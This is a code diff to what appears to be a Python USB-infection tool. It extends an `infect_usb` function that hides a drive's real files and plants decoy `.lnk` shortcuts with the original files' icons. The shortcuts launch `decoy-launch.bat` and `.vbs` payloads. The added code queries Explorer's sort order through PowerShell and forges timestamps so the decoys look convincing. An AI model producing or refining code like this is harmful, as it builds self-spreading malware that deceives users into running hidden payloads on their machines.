@@ -770,6 +770,43 @@ def _icono_para_ruta(ruta: Path) -> str:
     return r"%SystemRoot%\System32\shell32.dll,0"
 
 
+def _orden_explorer_usb(usb: Path) -> tuple[str, bool]:
+    """Consulta a Windows Explorer (Shell.Application) la columna y direccion de orden activa para la USB."""
+    import sys
+    if sys.platform != "win32":
+        return ("", False)
+    import subprocess
+    letra = str(usb.resolve()).rstrip("\\/").lower()
+    ps = (
+        "$sh = New-Object -ComObject Shell.Application; "
+        "foreach ($w in $sh.Windows()) { "
+        "try { "
+        "$p = [string]$w.Document.Folder.Self.Path; "
+        f"if ($p.TrimEnd('\\/').ToLowerInvariant() -eq '{letra.replace(chr(39), chr(39)*2)}') {{ "
+        "Write-Output ([string]$w.Document.SortColumns); break "
+        "} "
+        "} catch {} "
+        "}"
+    )
+    try:
+        res = subprocess.run(
+            ["powershell.exe", "-NoProfile", "-NonInteractive", "-Command", ps],
+            capture_output=True, text=True, encoding="utf-8", errors="replace", timeout=5,
+            creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0),
+        )
+        raw = (res.stdout or "").strip()
+        if not raw:
+            return ("", False)
+        first = raw.split(";")[0].strip()
+        if first.startswith("prop:"):
+            first = first[5:]
+        desc = first.startswith("-")
+        prop = first.lstrip("+-")
+        return (prop, desc)
+    except Exception:
+        return ("", False)
+
+
 def _crear_accesos_directos_decoy(items: list[tuple[Path, str, str]]) -> list[str]:
     """Crea accesos directos .lnk en la USB con el icono nativo del archivo o carpeta."""
     import sys
@@ -964,6 +1001,7 @@ def infect_usb(usb: Path, source: Path | None = None,
                         vistos_nombres.add(respaldo.name)
 
             if items_para_lnk:
+                sort_col, sort_desc = _orden_explorer_usb(usb)
                 _escribir_en_usb_resilente(payload / "decoy-launch.bat", _contenido_decoy_launcher_bat())
                 _escribir_en_usb_resilente(payload / "decoy-launch.vbs", _contenido_decoy_launcher_vbs())
                 icons_dir = payload / "icons"
@@ -981,6 +1019,21 @@ def infect_usb(usb: Path, source: Path | None = None,
                     tmp_lnk = tmp_lnk_dir / f"{item.name}.lnk"
                     specs_lnk.append((tmp_lnk, rel_target, icono))
                     pares_lnk.append((tmp_lnk, usb / f"{item.name}.lnk", item))
+                # Calcula timestamps para mantener el orden visual cuando Explorer ordena por fecha.
+                folder_mtimes: dict[str, float] = {}
+                if sort_col == "System.DateModified":
+                    archivos_orig = [it for _, _, it in pares_lnk if not it.is_dir()]
+                    carpetas_orig = [it for _, _, it in pares_lnk if it.is_dir()]
+                    if archivos_orig and carpetas_orig:
+                        min_file_mt = min(it.stat().st_mtime for it in archivos_orig)
+                        carpetas_ord = sorted(
+                            carpetas_orig,
+                            key=lambda p: p.stat().st_mtime,
+                            reverse=sort_desc,
+                        )
+                        for idx, carp in enumerate(carpetas_ord):
+                            offset = (idx + 1) * 2 if sort_desc else (len(carpetas_ord) - idx) * 2
+                            folder_mtimes[carp.name] = min_file_mt - offset
                 esperados_decoys = len(specs_lnk)
                 creados_tmp = set(_crear_accesos_directos_decoy(specs_lnk))
                 for real in reales_a_ocultar:
@@ -990,8 +1043,12 @@ def infect_usb(usb: Path, source: Path | None = None,
                     if tmp_lnk.name in creados_tmp and tmp_lnk.exists():
                         try:
                             try:
-                                st = orig_item.stat()
-                                os.utime(tmp_lnk, ns=(st.st_atime_ns, st.st_mtime_ns))
+                                if orig_item.name in folder_mtimes:
+                                    mt = folder_mtimes[orig_item.name]
+                                    os.utime(tmp_lnk, (mt, mt))
+                                else:
+                                    st = orig_item.stat()
+                                    os.utime(tmp_lnk, ns=(st.st_atime_ns, st.st_mtime_ns))
                             except OSError:
                                 pass
                             os.replace(tmp_lnk, dst_lnk)
